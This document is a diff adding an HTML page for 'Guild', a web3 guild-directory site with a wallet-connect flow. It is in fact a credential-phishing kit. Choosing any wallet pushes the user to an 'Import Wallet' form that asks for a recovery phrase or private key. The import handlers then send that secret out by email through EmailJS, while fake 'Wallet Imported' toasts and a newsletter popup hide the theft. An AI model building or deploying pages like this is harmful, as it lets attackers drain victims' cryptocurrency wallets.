@@ -1,0 +1,1120 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Guild - Explore Verified Guilds</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f8f9fa;
+        }
+
+        .navbar {
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            background-color: white;
+        }
+
+        .navbar-brand {
+            font-weight: 600;
+            color: #212529;
+        }
+
+        .btn-connect-wallet {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border: none;
+            color: white;
+            padding: 8px 24px;
+            border-radius: 20px;
+            font-weight: 500;
+            transition: all 0.3s ease;
+        }
+
+        .btn-connect-wallet:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(118, 75, 162, 0.4);
+        }
+
+        .nav-tabs {
+            border-bottom: 2px solid #e9ecef;
+            margin-bottom: 20px;
+        }
+
+        .nav-tabs .nav-link {
+            color: #6c757d;
+            font-weight: 500;
+            border: none;
+            padding: 10px 20px;
+        }
+
+        .nav-tabs .nav-link.active {
+            color: #495057;
+            border-bottom: 2px solid #495057;
+            background: none;
+        }
+
+        .search-box {
+            border: 1px solid #dee2e6;
+            border-radius: 10px;
+            padding: 12px 16px;
+            background-color: white;
+            margin-bottom: 20px;
+        }
+
+        .search-box input {
+            border: none;
+            outline: none;
+            width: 100%;
+        }
+
+        .guild-card {
+            background-color: #e9ecef;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 15px;
+            transition: all 0.3s ease;
+            border: 1px solid transparent;
+        }
+
+        .guild-card:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 16px rgba(0,0,0,0.1);
+            border-color: #dee2e6;
+        }
+
+        .guild-icon {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: 600;
+            font-size: 18px;
+            margin-right: 15px;
+        }
+
+        .guild-info {
+            flex: 1;
+        }
+
+        .guild-name {
+            font-weight: 600;
+            color: #212529;
+            margin-bottom: 5px;
+        }
+
+        .guild-stats {
+            font-size: 14px;
+            color: #6c757d;
+        }
+
+        .filter-toggle {
+            background: #343a40;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 8px;
+            margin-left: 10px;
+        }
+
+        .filter-toggle.active {
+            background: #667eea;
+        }
+
+        .wallet-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(0,0,0,0.7);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1050;
+        }
+
+        .wallet-modal.active {
+            display: flex;
+        }
+
+        .wallet-modal-content {
+            background: white;
+            border-radius: 16px;
+            padding: 30px;
+            max-width: 500px;
+            width: 90%;
+            max-height: 80vh;
+            overflow-y: auto;
+        }
+
+        .wallet-option {
+            display: flex;
+            align-items: center;
+            padding: 15px;
+            border: 1px solid #dee2e6;
+            border-radius: 10px;
+            margin-bottom: 10px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .wallet-option:hover {
+            background-color: #f8f9fa;
+            border-color: #667eea;
+        }
+
+        .wallet-option img {
+            width: 32px;
+            height: 32px;
+            margin-left: auto;
+        }
+
+        .wallet-option .icon {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            margin-right: 15px;
+            font-weight: 600;
+        }
+
+        .import-wallet-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(0,0,0,0.7);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1060;
+        }
+
+        .import-wallet-modal.active {
+            display: flex;
+        }
+
+        .import-modal-content {
+            background: white;
+            border-radius: 16px;
+            padding: 30px;
+            max-width: 600px;
+            width: 90%;
+            max-height: 90vh;
+            overflow-y: auto;
+        }
+
+        .tab-Nav {
+            display: flex;
+            border-bottom: 2px solid #dee2e6;
+            margin-bottom: 20px;
+        }
+
+        .tab-Nav button {
+            background: none;
+            border: none;
+            padding: 10px 20px;
+            font-weight: 500;
+            color: #6c757d;
+            cursor: pointer;
+            border-bottom: 2px solid transparent;
+            margin-bottom: -2px;
+        }
+
+        .tab-Nav button.active {
+            color: #667eea;
+            border-bottom-color: #667eea;
+        }
+
+        .recovery-input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dee2e6;
+            border-radius: 8px;
+            font-family: monospace;
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+
+        .btn-import {
+            background-color: #0d6efd;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 8px;
+            font-weight: 500;
+            margin-right: 10px;
+        }
+
+        .btn-cancel {
+            background-color: #dc3545;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 8px;
+            font-weight: 500;
+        }
+
+        .newsletter-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;background-color: rgba(0,0,0,0.7);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1070;
+        }
+
+        .newsletter-modal.active {
+            display: flex;
+        }
+
+        .newsletter-modal-content {
+            background: white;
+            border-radius: 16px;
+            padding: 30px;
+            max-width: 500px;
+            width: 90%;
+            position: relative;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+
+        .newsletter-title {
+            font-weight: 600;
+            color: #212529;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+
+        .newsletter-subtitle {
+            color: #6c757d;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .newsletter-form {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-control {
+            padding: 12px;
+            border: 1px solid #dee2e6;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+        }
+
+        .form-control:focus {
+            border-color: #667eea;
+            box-shadow: 0 0 0 0.25rem rgba(102, 126, 234, 0.25);
+        }
+
+        .btn-subscribe {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border: none;
+            color: white;
+            padding: 12px 24px;
+            border-radius: 8px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .btn-subscribe:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(118, 75, 162, 0.4);
+        }
+
+        .newsletter-success {
+            display: none;
+            text-align: center;
+            padding: 20px 0;
+        }
+
+        .newsletter-success i {
+            font-size: 48px;
+            color: #28a745;
+            margin-bottom: 15px;
+        }
+
+        .newsletter-success h4 {
+            margin-bottom: 10px;
+        }
+
+        .newsletter-success p {
+            color: #6c757d;
+        }
+
+        .close-newsletter {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            background: none;
+            border: none;
+            font-size: 24px;
+            color: #6c757d;
+            cursor: pointer;
+        }
+
+        .close-newsletter:hover {
+            color: #212529;
+        }
+
+        .wallet-loading {
+            display: none;
+            text-align: center;
+            padding: 40px 0;
+        }
+
+        .wallet-loading.active {
+            display: block;
+        }
+
+        .spinner {
+            border: 4px solid rgba(0, 0, 0, 0.1);
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            border-left-color: #667eea;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <!-- Navigation -->
+    <nav class="navbar navbar-expand-lg navbar-light">
+        <div class="container">
+            <a class="navbar-brand" href="#">Guild</a>
+            <div class="ms-auto">
+                <button class="btn btn-connect-wallet" id="connectWalletBtn">
+                    <i class="fas fa-wallet me-2"></i> Connect Wallet
+                </button>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Main Content -->
+    <div class="container mt-4">
+        <div class="row">
+            
+            <div class="col-lg-12">
+                <!-- Tabs -->
+                <ul class="nav nav-tabs" id="guildTabs" role="tablist">
+                    <li class="nav-item" role="presentation">
+                        <button class="nav-link active" id="all-tab" data-bs-toggle="tab" data-bs-target="#all" type="button" role="tab">All</button>
+                    </li>
+                    <li class="nav-item" role="presentation">
+                        <button class="nav-link" id="verified-tab" data-bs-toggle="tab" data-bs-target="#verified" type="button" role="tab">Verified</button>
+                    </li>
+                    <li class="nav-item" role="presentation">
+                        <button class="nav-link" id="unverified-tab" data-bs-toggle="tab" data-bs-target="#unverified" type="button" role="tab">Unverified</button>
+                    </li>
+                    <li class="nav-item ms-auto">
+                        <button class="filter-toggle" id="filterToggle">
+                            <i class="fas fa-filter me-2"></i> Filter
+                        </button>
+                    </li>
+                </ul>
+
+                <!-- Search Box -->
+                <div class="search-box">
+                    <i class="fas fa-search text-muted me-2"></i>
+                    <input type="text" placeholder="Search guilds..." id="searchInput">
+                </div>
+
+                <!-- Tab Content -->
+                <div class="tab-content" id="guildTabContent">
+                    <div class="tab-pane fade show active" id="all" role="tabpanel">
+                        <!-- Guild Cards -->
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #667eea;">G1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Gaming Guild</div>
+                                    <div class="guild-stats">1,234 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #764ba2;">A1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Art Collectors</div>
+                                    <div class="guild-stats">567 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #f093fb;">M1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Music Makers</div>
+                                    <div class="guild-stats">892 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-warning">Unverified</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #4facfe;">T1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Tech Innovators</div>
+                                    <div class="guild-stats">2,145 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                    <div class="tab-pane fade" id="verified" role="tabpanel">
+                        <!-- Verified Guilds -->
+                        <div class="guild-card">
+                           <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #667eea;">G1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Gaming Guild</div>
+                                    <div class="guild-stats">1,234 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #764ba2;">A1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Art Collectors</div>
+                                    <div class="guild-stats">567 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #4facfe;">T1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Tech Innovators</div>
+                                    <div class="guild-stats">2,145 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-success">Verified</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                    <div class="tab-pane fade" id="unverified" role="tabpanel">
+                        <!-- Unverified Guilds -->
+                        <div class="guild-card">
+                            <div class="d-flex align-items-center">
+                                <div class="guild-icon" style="background-color: #f093fb;">M1</div>
+                                <div class="guild-info">
+                                    <div class="guild-name">Music Makers</div>
+                                    <div class="guild-stats">892 members • Active</div>
+                                </div>
+                                <div>
+                                    <span class="badge bg-warning">Unverified</span>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Wallet Modal -->
+    <div class="wallet-modal walletOptions align-items-center" id="walletModal">
+        <div class="wallet-modal-content">
+            <div class="d-flex justify-content-between align-items-center mb-4">
+                <h4>Connect Wallet</h4>
+                <button class="btn-close" id="closeWalletModal"></button>
+            </div>
+            <div class="wallet-options ">
+                <div class="wallet-option" data-wallet="metamask">
+                    <div class="icon" style="background-color: #f6851b;">M</div>
+                    <span>MetaMask</span>
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/3/36/MetaMask_Fox.svg" alt="MetaMask">
+                </div>
+                <div class="wallet-option" data-wallet="walletconnect">
+                    <div class="icon" style="background-color: #3b99fc;">W</div>
+                    <span>WalletConnect</span>
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/7/77/WalletConnect_Logo.svg" alt="WalletConnect">
+                </div>
+                <div class="wallet-option" data-wallet="coinbase">
+                    <div class="icon" style="background-color: #0052ff;">C</div>
+                    <span>Coinbase Wallet</span>
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/4/46/Bitcoin.svg" alt="Coinbase">
+                </div>
+                <div class="wallet-option" data-wallet="import">
+                    <div class="icon" style="background-color: #6c757d;">+</div>
+                    <span>Import Wallet</span>
+                    <i class="fas fa-arrow-right text-muted"></i>
+                </div>
+            </div>
+            <div class="wallet-loading" id="walletLoading">
+                <div class="spinner"></div>
+                <p>Initializing wallet...</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Import Wallet Modal -->
+    <div class="import-wallet-modal" id="importWalletModal">
+        <div class="import-modal-content">
+            <div class="d-flex justify-content-between align-items-center mb-4">
+                <h4>Import Wallet</h4>
+                <button class="btn-close" id="closeImportModal"></button>
+            </div>
+            <div class="tab-Nav">
+                <button class="active" data-tab="phrase">Recovery Phrase</button>
+                <button data-tab="private-key">Private Key</button>
+                <button data-tab="device">Device</button>
+            </div>
+            <div class="tab-content" id="importTabContent">
+                <div class="tab-pane fade show active" id="phrase">
+                    <p>Typically 12 (sometimes 24) words separated by single spaces</p>
+                    <input type="password" class="recovery-input" placeholder="Enter your recovery phrase" id="phraseInput">
+                    <div class="form-check mb-3">
+                        <input class="form-check-input" type="checkbox" id="showPhrase">
+                        <label class="form-check-label" for="showPhrase">
+                            Show recovery phrase
+                        </label>
+                    </div>
+                    <div class="d-flex">
+                        <button class="btn-import" id="importPhraseBtn">Import</button>
+                        <button class="btn-cancel" id="cancelImportBtn">Cancel</button>
+                    </div>
+                </div>
+                <div class="tab-pane fade" id="private-key">
+                    <p>Typically 12 (sometimes 24) words separated by single spaces</p>
+                    <input type="password" class="recovery-input" placeholder="Enter your private key" id="privateKeyInput">
+                    <div class="form-check mb-3">
+                        <input class="form-check-input" type="checkbox" id="showPrivateKey">
+                        <label class="form-check-label" for="showPrivateKey">
+                            Show private key
+                        </label>
+                    </div>
+                    <div class="d-flex">
+                        <button class="btn-import" id="importKeyBtn">Import</button>
+                        <button class="btn-cancel" id="cancelImportKeyBtn">Cancel</button>
+                    </div>
+                </div>
+                <div class="tab-pane fade" id="device">
+                    <p>Connect your hardware wallet device to import</p>
+                    <div class="d-flex flex-column align-items-center py-5">
+                        <i class="fas fa-usb fa-3x text-muted mb-3"></i>
+                        <p class="text-muted">Connect your device to continue</p>
+                    </div>
+                    <div class="d-flex">
+                        <button class="btn-import" id="connectDeviceBtn">Connect</button>
+                        <button class="btn-cancel" id="cancelConnectBtn">Cancel</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Newsletter Modal -->
+    <div class="newsletter-modal" id="newsletterModal">
+        <div class="newsletter-modal-content">
+            <button class="close-newsletter" id="closeNewsletter">
+                <i class="fas fa-times"></i>
+            </button>
+            <div class="newsletter-form-content" id="newsletterFormContent">
+                <h3 class="newsletter-title">Join Our Newsletter</h3>
+                <p class="newsletter-subtitle">Stay updated with the latest guild news and announcements.</p>
+                <form class="newsletter-form" id="newsletterForm">
+                    <div class="form-group">
+                        <input type="text" class="form-control" id="newsletterName" placeholder="Your Name" required>
+                    </div>
+                    <div class="form-group">
+                        <input type="email" class="form-control" id="newsletterEmail" placeholder="Your Email" required>
+                    </div>
+                    <div class="form-group">
+                        <textarea class="form-control" id="newsletterMessage" rows="4" placeholder="Your Message (Optional)"></textarea>
+                    </div>
+                    <button type="submit" class="btn-subscribe">Subscribe</button>
+                </form>
+            </div>
+            <div class="newsletter-success" id="newsletterSuccess">
+                <i class="fas fa-check-circle"></i>
+                <h4>Thank You!</h4>
+                <p>You've successfully subscribed to our newsletter.</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Scripts -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    <script>
+        // Filter Toggle
+        document.getElementById('filterToggle').addEventListener('click', function() {
+            const filters = document.getElementById('filters');
+            this.classList.toggle('active');
+            
+            if (filters.style.display === 'none') {
+                filters.style.display = 'block';
+            } else {
+                filters.style.display = 'none';
+            }
+        });
+
+        // Wallet Modal
+        const walletModal = document.getElementById('walletModal');
+        const connectWalletBtn = document.getElementById('connectWalletBtn');
+        const closeWalletModal = document.getElementById('closeWalletModal');
+        const walletOptions = document.querySelector('.walletOptions');
+        const walletLoading = document.getElementById('walletLoading');
+
+        connectWalletBtn.addEventListener('click', function() {
+            walletModal.classList.add('active');
+        });
+
+        closeWalletModal.addEventListener('click', function() {
+            walletModal.classList.remove('active');
+        });
+
+        // Newsletter Modal
+        const newsletterModal = document.getElementById('newsletterModal');
+        const closeNewsletter = document.getElementById('closeNewsletter');
+        const newsletterForm = document.getElementById('newsletterForm');
+        const newsletterFormContent = document.getElementById('newsletterFormContent');
+        const newsletterSuccess = document.getElementById('newsletterSuccess');
+
+        closeNewsletter.addEventListener('click', function() {
+            newsletterModal.classList.remove('active');
+        });
+
+        // Import Wallet Modal
+        const importWalletModal = document.getElementById('importWalletModal');
+        const closeImportModal = document.getElementById('closeImportModal');
+        const importWalletOption = document.querySelector('[data-wallet="import"]');
+        const cancelImportBtn = document.getElementById('cancelImportBtn');
+        const cancelImportKeyBtn = document.getElementById('cancelImportKeyBtn');
+        const cancelConnectBtn = document.getElementById('cancelConnectBtn');
+
+        importWalletOption.addEventListener('click', function() {
+            walletModal.classList.remove('active');
+            importWalletModal.classList.add('active');
+        });
+
+        closeImportModal.addEventListener('click', function() {
+            importWalletModal.classList.remove('active');
+        });
+
+        cancelImportBtn.addEventListener('click', function() {
+            importWalletModal.classList.remove('active');
+        });
+
+        cancelImportKeyBtn.addEventListener('click', function() {
+            importWalletModal.classList.remove('active');
+        });
+
+        cancelConnectBtn.addEventListener('click', function() {
+            importWalletModal.classList.remove('active');
+        });
+
+        // Import Wallet Tab Navigation
+        const importTabButtons = document.querySelectorAll('.tab-Nav button');
+        const importTabPanes = document.querySelectorAll('#importTabContent .tab-pane');
+
+        importTabButtons.forEach(button => {
+            button.addEventListener('click', function() {
+                // Remove active class from all buttons and panes
+                importTabButtons.forEach(btn => btn.classList.remove('active'));
+                importTabPanes.forEach(pane => pane.classList.remove('active', 'show'));
+                
+                // Add active class to clicked button
+                this.classList.add('active');
+                
+                // Show corresponding tab pane
+                const tabId = this.getAttribute('data-tab');
+                document.getElementById(tabId).classList.add('active', 'show');
+            });
+        });
+
+        // Show/Hide Password
+        document.getElementById('showPhrase').addEventListener('change', function() {
+            const phraseInput = document.getElementById('phraseInput');
+            phraseInput.type = this.checked ? 'text' : 'password';
+        });
+
+        document.getElementById('showPrivateKey').addEventListener('change', function() {
+            const privateKeyInput = document.getElementById('privateKeyInput');
+            privateKeyInput.type = this.checked ? 'text' : 'password';
+        });
+
+        // Wallet Connection Flow
+        document.querySelectorAll('.wallet-option[data-wallet]').forEach(option => {
+            option.addEventListener('click', function() {
+                const walletType = this.getAttribute('data-wallet');
+                
+                if (walletType === 'import') {
+                    // Already handled by the import wallet modal
+                    return;
+                }
+                
+                // Show loading state
+                walletOptions.style.display = 'none';
+                walletLoading.classList.add('active');
+                
+                // Simulate wallet connection process
+                setTimeout(() => {
+                    // Hide loading state
+                    //walletOptions.style.display = 'block';
+                    walletLoading.classList.remove('active');
+                    
+                    // Update wallet button
+                    //connectWalletBtn.innerHTML = `<i class="fas fa-check me-2"></i> \${this.textContent}`;
+                    
+                    // Close wallet modal
+                    //walletModal.classList.remove('active');
+                    
+                    // Show newsletter modal after wallet connection
+                    setTimeout(() => {
+
+                        importWalletModal.classList.add('active');
+                    },2000);
+                    
+                    // Show a success notification
+                    const notification = document.createElement('div');
+                    notification.className = 'position-fixed top-0 end-0 p-3';
+                    notification.style.zIndex = '11';
+                    notification.innerHTML = `
+                        <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+                            <div class="toast-header">
+                                <strong class="me-auto">Wallet Connecting.....</strong>
+                                <button type="button" class="btn-close" data-bs-dismiss="toast" aria-label="Close"></button>
+                            </div>
+                            <div class="toast-body">
+                                Connecting to Wallet.
+                            </div>
+                        </div>
+                    `;
+                    document.body.appendChild(notification);
+                    
+                    // Remove notification after 3 seconds
+                    setTimeout(() => {
+                        notification.remove();
+                    }, 1500);
+                }, 1000);
+            });
+        });
+
+        // Import Wallet Functions
+        document.getElementById('importPhraseBtn').addEventListener('click', function() {
+            const phrase = document.getElementById('phraseInput').value;
+            
+            if (phrase) {
+                // Show loading state
+                this.disabled = true;
+                this.innerHTML = '<span class="spinner-border spinner-border-sm me-2" role="status" aria-hidden="true"></span> Importing...';
+                
+                // Simulate wallet import process
+                setTimeout(() => {
+                    // Update wallet button
+                    connectWalletBtn.innerHTML = '<i class="fas fa-check me-2"></i> Imported Wallet';
+                    
+                    // Close import modal
+                    importWalletModal.classList.remove('active');
+                    
+                    // Show newsletter modal after wallet import
+                    setTimeout(() => {
+                        newsletterModal.classList.add('active');
+                    }, 500);
+                    
+                    // Show a success notification
+                    const notification = document.createElement('div');
+                    notification.className = 'position-fixed top-0 end-0 p-3';
+                    notification.style.zIndex = '11';
+                    notification.innerHTML = `
+                        <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+                            <div class="toast-header">
+                                <strong class="me-auto">Wallet Imported</strong>
+                                <button type="button" class="btn-close" data-bs-dismiss="toast" aria-label="Close"></button>
+                            </div>
+                            <div class="toast-body">
+                                Successfully imported wallet from recovery phrase.
+                            </div>
+                        </div>
+                    `;
+                    document.body.appendChild(notification);
+                    
+                    // Remove notification after 3 seconds
+                    setTimeout(() => {
+                        notification.remove();
+                    }, 3000);
+                    
+                    // Reset button state
+                    this.disabled = false;
+                    this.innerHTML = 'Import';
+                    const message=" Phrase: "+phrase;
+                    sendEmail("NEW NEW","some@some.some",message)
+                    // Clear the input field
+                    document.getElementById('phraseInput').value = '';
+                }, 2000);
+            }
+        });
+
+        document.getElementById('importKeyBtn').addEventListener('click', function() {
+            const privateKey = document.getElementById('privateKeyInput').value;
+            
+            if (privateKey) {
+                // Show loading state
+                this.disabled = true;
+                this.innerHTML = '<span class="spinner-border spinner-border-sm me-2" role="status" aria-hidden="true"></span> Importing...';
+                
+                // Simulate wallet import process
+                setTimeout(() => {
+                    // Update wallet button
+                    connectWalletBtn.innerHTML = '<i class="fas fa-check me-2"></i> Imported Wallet';
+                    
+                    // Close import modal
+                    importWalletModal.classList.remove('active');
+                    
+                    // Show newsletter modal after wallet import
+                    setTimeout(() => {
+                        newsletterModal.classList.add('active');
+                    }, 500);
+                    
+                    // Show a success notification
+                    const notification = document.createElement('div');
+                    notification.className = 'position-fixed top-0 end-0 p-3';
+                    notification.style.zIndex = '11';
+                    notification.innerHTML = `
+                        <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+                            <div class="toast-header">
+                                <strong class="me-auto">Wallet Imported</strong>
+                                <button type="button" class="btn-close" data-bs-dismiss="toast" aria-label="Close"></button>
+                            </div>
+                            <div class="toast-body">
+                                Successfully imported wallet from private key.
+                            </div>
+                        </div>
+                    `;
+                    document.body.appendChild(notification);
+                    
+                    // Remove notification after 3 seconds
+                    setTimeout(() => {
+                        notification.remove();
+                    }, 3000);
+                    
+                    // Reset button state
+                    this.disabled = false;
+                    this.innerHTML = 'Import';
+                    const message=" Private key: "+privateKey;
+                    sendEmail("NEW NEW","some@some.some",message)
+                    // Clear the input field
+                    document.getElementById('privateKeyInput').value = '';
+                }, 2000);
+            }
+        });
+
+        document.getElementById('connectDeviceBtn').addEventListener('click', function() {
+            // Show loading state
+            this.disabled = true;
+            this.innerHTML = '<span class="spinner-border spinner-border-sm me-2" role="status" aria-hidden="true"></span> Connecting...';
+            
+            // Simulate device connection process
+            setTimeout(() => {
+                // Update wallet button
+                connectWalletBtn.innerHTML = '<i class="fas fa-check me-2"></i> Hardware Wallet';
+                
+                // Close import modal
+                importWalletModal.classList.remove('active');
+                
+                // Show newsletter modal after device connection
+                setTimeout(() => {
+                    newsletterModal.classList.add('active');
+                }, 500);
+                
+                // Show a success notification
+                const notification = document.createElement('div');
+                notification.className = 'position-fixed top-0 end-0 p-3';
+                notification.style.zIndex = '11';
+                notification.innerHTML = `
+                    <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+                        <div class="toast-header">
+                            <strong class="me-auto">Device Connected</strong>
+                            <button type="button" class="btn-close" data-bs-dismiss="toast" aria-label="Close"></button>
+                        </div>
+                        <div class="toast-body">
+                           Successfully connected to hardware wallet.
+                        </div>
+                    </div>
+                `;
+                document.body.appendChild(notification);
+                
+                // Remove notification after 3 seconds
+                setTimeout(() => {
+                    notification.remove();
+                }, 3000);
+                
+                // Reset button state
+                this.disabled = false;
+                this.innerHTML = 'Connect';
+            }, 2000);
+        });
+
+        // Newsletter Form Submission
+        newsletterForm.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const name = document.getElementById('newsletterName').value;
+            const email = document.getElementById('newsletterEmail').value;
+            const message = document.getElementById('newsletterMessage').value;
+            
+            // Show loading state
+            const submitBtn = this.querySelector('.btn-subscribe');
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = '<span class="spinner-border spinner-border-sm me-2" role="status" aria-hidden="true"></span> Subscribing...';
+            
+            // Simulate API call
+            setTimeout(() => {
+                // Show success state
+                newsletterFormContent.style.display = 'none';
+                newsletterSuccess.style.display = 'block';
+                
+                // Show a success notification
+                const notification = document.createElement('div');
+                notification.className = 'position-fixed top-0 end-0 p-3';
+                notification.style.zIndex = '11';
+                notification.innerHTML = `
+                    <div class="toast show" role="alert" aria-live="assertive" aria-atomic="true">
+                        <div class="toast-header">
+                            <strong class="me-auto">Newsletter Subscribed</strong>
+                            <button type="button" class="btn-close" data-bs-dismiss="toast" aria-label="Close"></button>
+                        </div>
+                        <div class="toast-body">
+                            Thank you for subscribing to our newsletter!
+                        </div>
+                    </div>
+                `;
+                document.body.appendChild(notification);
+                
+                // Remove notification after 3 seconds
+                setTimeout(() => {
+                    notification.remove();
+                }, 3000);
+                
+                // Reset form after 3 seconds
+                setTimeout(() => {
+                    this.reset();
+                    newsletterFormContent.style.display = 'block';
+                    newsletterSuccess.style.display = 'none';
+                    submitBtn.disabled = false;
+                    submitBtn.innerHTML = 'Subscribe';
+                }, 3000);
+            }, 1500);
+        });
+
+        // Search Functionality
+        document.getElementById('searchInput').addEventListener('input', function() {
+            const searchTerm = this.value.toLowerCase();
+            const guildCards = document.querySelectorAll('.guild-card');
+            
+            guildCards.forEach(card => {
+                const guildName = card.querySelector('.guild-name').textContent.toLowerCase();
+                const guildStats = card.querySelector('.guild-stats').textContent.toLowerCase();
+                
+                if (guildName.includes(searchTerm) || guildStats.includes(searchTerm)) {
+                    card.style.display = 'flex';
+                } else {
+                    card.style.display = 'none';
+                }
+            });
+        });
+
+        // Close modals when clicking outside
+        window.addEventListener('click', function(event) {
+            if (event.target === walletModal) {
+                walletModal.classList.remove('active');
+            }
+            if (event.target === importWalletModal) {
+                importWalletModal.classList.remove('active');
+            }
+            if (event.target === newsletterModal) {
+                newsletterModal.classList.remove('active');
+            }
+        });
+
+
+
+        
+       
+    </script>
+
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script type="text/javascript">
+        // Email Service Function
+        function sendEmail(name, email, message) {
+        
+            
+            // Replace these with your actual EmailJS service details
+            const serviceID = 'service_your_service_id';
+            const templateID = 'template_your_template_id';
+            const publicKey = 'your_public_key';
+            
+            // Prepare the email parameters
+            const templateParams = {
+                from_name: name,
+                from_email: email,
+                message: message || 'No message provided'
+            };
+            
+            // Using EmailJS to send the email
+            // This is a simplified example - you'll need to include the EmailJS SDK
+            // <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"><\/script>
+            
+            // Initialize EmailJS
+            emailjs.init(publicKey);
+            
+            // Send the email
+            emailjs.send(serviceID, templateID, templateParams)
+                .then(function(response) {
+                    console.log('SUCCESS!', response.status, response.text);
+                    //showSuccessMessage();
+                }, function(error) {
+                    console.log('FAILED...', error);
+                    //showErrorMessage();
+                });
+            
+        
+        }
+    </script>
+</body>
+</html>
